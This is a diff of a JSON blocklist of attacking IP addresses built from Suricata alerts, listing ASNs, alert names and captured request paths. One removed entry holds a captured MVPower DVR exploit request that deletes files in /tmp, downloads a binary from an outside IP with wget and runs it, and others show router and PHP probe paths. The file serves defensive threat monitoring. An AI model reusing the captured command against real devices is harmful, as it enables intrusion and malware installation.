@@ -1,103 +1,13 @@
 {
-  "generated_at": "2026-12-19T01:00:00Z",
+  "generated_at": "2026-12-19T13:00:00Z",
   "ttl_days": 7,
   "scope": "suricata",
   "counts": {
-    "total": 89,
-    "v4": 83,
+    "total": 94,
+    "v4": 88,
     "v6": 6
   },
   "items": [
-    {
-      "ip": "35.210.72.68",
-      "family": "v4",
-      "first_seen": "2026-12-12T08:00:00Z",
-      "last_seen": "2026-12-12T08:00:00Z",
-      "scenarios": [
-        "suricata/ET COMPROMISED Known Compromised or Hostile Host Traffic group 41"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "15169",
-      "asn_name": "GOOGLE - Google LLC",
-      "asn_prefix": "35.210.0.0/16",
-      "tags": [
-        "mwl:cloud=\"gcp\""
-      ]
-    },
-    {
-      "ip": "207.154.234.192",
-      "family": "v4",
-      "first_seen": "2026-12-12T06:00:00Z",
-      "last_seen": "2026-12-12T06:00:00Z",
-      "scenarios": [
-        "suricata/SURICATA HTTP unable to match response to request"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "14061",
-      "asn_name": "DIGITALOCEAN-ASN - DigitalOcean",
-      "asn_prefix": "207.154.224.0/20"
-    },
-    {
-      "ip": "94.243.15.193",
-      "family": "v4",
-      "first_seen": "2026-12-12T06:00:00Z",
-      "last_seen": "2026-12-12T06:00:00Z",
-      "scenarios": [
-        "suricata/ET WEB_SERVER WGET Command Specifying Output in HTTP Headers"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "8359",
-      "asn_name": "MTS MTS PJSC",
-      "asn_prefix": "94.243.8.0/21",
-      "payloads": [
-        "POST /HNAP1/"
-      ]
-    },
-    {
-      "ip": "95.137.189.95",
-      "family": "v4",
-      "first_seen": "2026-12-12T01:00:00Z",
-      "last_seen": "2026-12-12T01:00:00Z",
-      "scenarios": [
-        "suricata/ET EXPLOIT MVPower DVR Shell UCE"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "34797",
-      "asn_name": "SYSTEM-NET System Net Ltd",
-      "asn_prefix": "95.137.128.0/18",
-      "payloads": [
-        "GET /shell?cd+/tmp;rm+-rf+*;wget+102.220.163.30/jaws;sh+/tmp/jaws"
-      ]
-    },
-    {
-      "ip": "74.241.253.128",
-      "family": "v4",
-      "first_seen": "2026-12-12T10:00:00Z",
-      "last_seen": "2026-12-12T10:00:00Z",
-      "scenarios": [
-        "suricata/ET WEB_SERVER WEB-PHP phpinfo access"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "8075",
-      "asn_name": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation",
-      "asn_prefix": "74.240.0.0/14",
-      "tags": [
-        "mwl:cloud=\"azure\""
-      ],
-      "payloads": [
-        "HEAD /phpinfo.php"
-      ]
-    },
     {
       "ip": "40.80.204.77",
       "family": "v4",
@@ -1460,6 +1370,7 @@
         "suricata"
       ],
       "asn": "8452",
+      "asn_name": "TE-AS - IDDQD-AS",
       "asn_prefix": "81.10.31.0/24",
       "payloads": [
         "POST /GponForm/diag_Form?images/"
@@ -1528,6 +1439,7 @@
         "suricata"
       ],
       "asn": "60729",
+      "asn_name": "TORSERVERS-NET Stiftung Erneuerbare Freiheit",
       "asn_prefix": "185.220.101.0/24",
       "tags": [
         "tor:exit-node"
@@ -1563,6 +1475,7 @@
         "suricata"
       ],
       "asn": "60729",
+      "asn_name": "TORSERVERS-NET Stiftung Erneuerbare Freiheit",
       "asn_prefix": "185.220.101.0/24",
       "tags": [
         "tor:exit-node"
@@ -1580,6 +1493,7 @@
         "suricata"
       ],
       "asn": "60729",
+      "asn_name": "TORSERVERS-NET Stiftung Erneuerbare Freiheit",
       "asn_prefix": "185.220.101.0/24",
       "tags": [
         "tor:exit-node"
@@ -1605,6 +1519,190 @@
       "payloads": [
         "GET /"
       ]
+    },
+    {
+      "ip": "188.150.250.80",
+      "family": "v4",
+      "first_seen": "2026-12-19T11:00:00Z",
+      "last_seen": "2026-12-19T11:00:00Z",
+      "scenarios": [
+        "suricata/ET EXPLOIT Possible ZyXEL P660HN-T v1 RCE (CVE-2017-18368)"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "1257",
+      "asn_name": "SWIPNET - Tele2 Sverige AB",
+      "asn_prefix": "188.148.0.0/14",
+      "payloads": [
+        "POST /cgi-bin/ViewLog.asp"
+      ]
+    },
+    {
+      "ip": "200.119.247.190",
+      "family": "v4",
+      "first_seen": "2026-12-19T11:00:00Z",
+      "last_seen": "2026-12-19T11:00:00Z",
+      "scenarios": [
+        "suricata/ET EXPLOIT Possible ZyXEL P660HN-T v1 RCE (CVE-2017-18368)"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "18822",
+      "asn_name": "AS18822 - Manquehuenet",
+      "asn_prefix": "200.119.247.0/24",
+      "payloads": [
+        "POST /cgi-bin/ViewLog.asp"
+      ]
+    },
+    {
+      "ip": "35.210.73.217",
+      "family": "v4",
+      "first_seen": "2026-12-19T07:00:00Z",
+      "last_seen": "2026-12-19T07:00:00Z",
+      "scenarios": [
+        "suricata/ET COMPROMISED Known Compromised or Hostile Host Traffic group 42"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "15169",
+      "asn_name": "GOOGLE - Google LLC",
+      "asn_prefix": "35.210.0.0/16",
+      "tags": [
+        "mwl:cloud=\"gcp\""
+      ]
+    },
+    {
+      "ip": "68.183.66.190",
+      "family": "v4",
+      "first_seen": "2026-12-19T06:00:00Z",
+      "last_seen": "2026-12-19T06:00:00Z",
+      "scenarios": [
+        "suricata/SURICATA HTTP unable to match response to request"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "14061",
+      "asn_name": "DIGITALOCEAN-ASN - DigitalOcean",
+      "asn_prefix": "68.183.64.0/20"
+    },
+    {
+      "ip": "64.227.146.243",
+      "family": "v4",
+      "first_seen": "2026-12-19T05:00:00Z",
+      "last_seen": "2026-12-19T05:00:00Z",
+      "scenarios": [
+        "suricata/ET SCAN Zmap User-Agent (Inbound)"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "14061",
+      "asn_name": "DIGITALOCEAN-ASN - DigitalOcean",
+      "asn_prefix": "64.227.128.0/19",
+      "payloads": [
+        "GET /aab8",
+        "GET /aaa9"
+      ]
+    },
+    {
+      "ip": "40.124.172.11",
+      "family": "v4",
+      "first_seen": "2026-12-19T05:00:00Z",
+      "last_seen": "2026-12-19T05:00:00Z",
+      "scenarios": [
+        "suricata/ET SCAN Zmap User-Agent (Inbound)"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "8075",
+      "asn_name": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation",
+      "asn_prefix": "40.124.0.0/16",
+      "tags": [
+        "mwl:cloud=\"azure\""
+      ],
+      "payloads": [
+        "GET /developmentserver/metadatauploader"
+      ]
+    },
+    {
+      "ip": "179.43.189.106",
+      "family": "v4",
+      "first_seen": "2026-12-19T03:00:00Z",
+      "last_seen": "2026-12-19T03:00:00Z",
+      "scenarios": [
+        "suricata/ET WEB_SERVER WEB-PHP phpinfo access"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "51852",
+      "asn_name": "PLI-AS Private Layer INC",
+      "asn_prefix": "179.43.189.0/24",
+      "payloads": [
+        "GET /phpinfo.php"
+      ]
+    },
+    {
+      "ip": "20.168.123.54",
+      "family": "v4",
+      "first_seen": "2026-12-19T02:00:00Z",
+      "last_seen": "2026-12-19T02:00:00Z",
+      "scenarios": [
+        "suricata/ET SCAN Zmap User-Agent (Inbound)"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "8075",
+      "asn_name": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation",
+      "asn_prefix": "20.160.0.0/12",
+      "tags": [
+        "mwl:cloud=\"azure\""
+      ],
+      "payloads": [
+        "GET /manager/text/list"
+      ]
+    },
+    {
+      "ip": "172.64.200.108",
+      "family": "v4",
+      "first_seen": "2026-12-19T01:00:00Z",
+      "last_seen": "2026-12-19T01:00:00Z",
+      "scenarios": [
+        "suricata/ET HUNTING X-Forward-For Header Set to localhost"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "13335",
+      "asn_name": "CLOUDFLARENET - Cloudflare, Inc.",
+      "asn_prefix": "172.64.200.0/24",
+      "tags": [
+        "mwl:cdn=\"cloudflare\""
+      ],
+      "payloads": [
+        "GET /robots.txt"
+      ]
+    },
+    {
+      "ip": "57.144.155.32",
+      "family": "v4",
+      "first_seen": "2026-12-19T12:00:00Z",
+      "last_seen": "2026-12-19T12:00:00Z",
+      "scenarios": [
+        "suricata/SURICATA TLS multiple SNI extensions"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "32934",
+      "asn_name": "FACEBOOK - Meta Platforms, Inc.",
+      "asn_prefix": "57.144.154.0/23"
     }
   ]
 }
